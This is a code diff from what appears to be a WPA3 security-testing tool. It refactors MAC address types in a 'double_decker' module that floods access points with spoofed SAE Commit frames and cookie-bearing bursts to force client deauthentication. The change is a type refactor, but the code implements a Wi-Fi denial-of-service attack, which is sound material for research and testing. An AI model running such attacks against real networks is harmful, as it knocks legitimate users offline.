@@ -7,6 +7,7 @@
 #include "attacks/DoS_hard/PMK_gobbler/pmk_gobbler.h"
 #include "attacks/DoS_hard/cookie_guzzler/capture_commit_values.h"
 #include "attacks/DoS_hard/dos_helpers.h"
+#include "attacks/mc_mitm/wifi_util.h"
 #include "attacks/DoS_soft/bl0ck/bl0ck.h"
 #include "attacks/sae_helper.h"
 #include "config/RunStatus.h"
@@ -22,8 +23,8 @@ using namespace chrono;
 
 namespace wpa3_tester::double_decker {
 
-static vector<HWAddress<6>> build_pre_acm_pool(RunStatus &rs, const int pool_size, const bool use_connected_stas) {
-	vector<HWAddress<6>> pool;
+static vector<MacAddr> build_pre_acm_pool(RunStatus &rs, const int pool_size, const bool use_connected_stas) {
+	vector<MacAddr> pool;
 	const auto att_mac = rs.get_actor("attacker").get(SK::mac);
 	if(use_connected_stas) {
 		pool = dos_helpers::get_connected_stas(rs);
@@ -45,7 +46,7 @@ static vector<HWAddress<6>> build_pre_acm_pool(RunStatus &rs, const int pool_siz
 // Muted Peer: repeatedly send Commit from client_mac + cookie so AP enters SAE state for that MAC,
 // then AP retransmits its Commit to client_mac (ath_masker ACKs), exhausts dot11RSNASAESync, deauths.
 static void muted_peer_burst(const string &att_iface, const string &att_mac,
-	const HWAddress<6> &client_mac, const HWAddress<6> &ap_mac, pmk_gobbler::CookieStore &store,
+	const MacAddr &client_mac, const MacAddr &ap_mac, pmk_gobbler::CookieStore &store,
 	const int attack_time_sec, const sae_helper::SAEPair &sae_params, const size_t burst_size,
 	const size_t fps, const int cookie_wait_ms) {
 	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(att_iface);
@@ -89,8 +90,8 @@ static void muted_peer_burst(const string &att_iface, const string &att_mac,
 	store.stop.store(true);
 }
 
-static void send_pre_acm_commits(const string &att_iface, const HWAddress<6> &ap_mac,
-	const vector<HWAddress<6>> &pool, const sae_helper::SAEPair &sae_params) {
+static void send_pre_acm_commits(const string &att_iface, const MacAddr &ap_mac,
+	const vector<MacAddr> &pool, const sae_helper::SAEPair &sae_params) {
 	auto [fd, addr] = bl0ck_attack::get_unblocking_socket(att_iface);
 	for(const auto &mac : pool) {
 		const auto bytes = sae_helper::make_sae_commit(ap_mac, mac, sae_params).serialize();
@@ -105,7 +106,7 @@ void run_attack(RunStatus &rs) {
 	const ActorPtr att = rs.get_actor("attacker");
 	const ActorPtr ap = rs.get_actor("ap");
 	const ActorPtr client = rs.get_actor("client");
-	const HWAddress<6> client_mac = client.get(SK::mac);
+	const MacAddr client_mac = client.get(SK::mac);
 
 	const auto &att_cfg = rs.config().at("attack_config");
 	const int attack_time = att_cfg.at("attack_time_sec").get<int>();
@@ -118,7 +119,7 @@ void run_attack(RunStatus &rs) {
 	const bool use_connected_stas = att_cfg.at("use_connected_stas").get<bool>();
 	const int refresh_interval = att_cfg.at("refresh_pre_acm_interval_sec").get<int>();
 
-	const HWAddress<6> ap_mac = ap.get(SK::mac);
+	const MacAddr ap_mac = ap.get(SK::mac);
 	const string att_iface = att.get(SK::iface);
 
 	log(LogLevel::INFO, "Probing supported DH groups...");
@@ -133,7 +134,7 @@ void run_attack(RunStatus &rs) {
 	const sae_helper::SAEPair &base_params = sae_per_group.at(available_groups.front());
 
 	const int pool_size = max(1, acm_threshold - 1);
-	const vector<HWAddress<6>> pre_acm_pool = build_pre_acm_pool(rs, pool_size, use_connected_stas);
+	const vector<MacAddr> pre_acm_pool = build_pre_acm_pool(rs, pool_size, use_connected_stas);
 
 	rs.start_observers();
 	interruptible_sleep(seconds(att_cfg.at("sleep_before_sec").get<int>()));
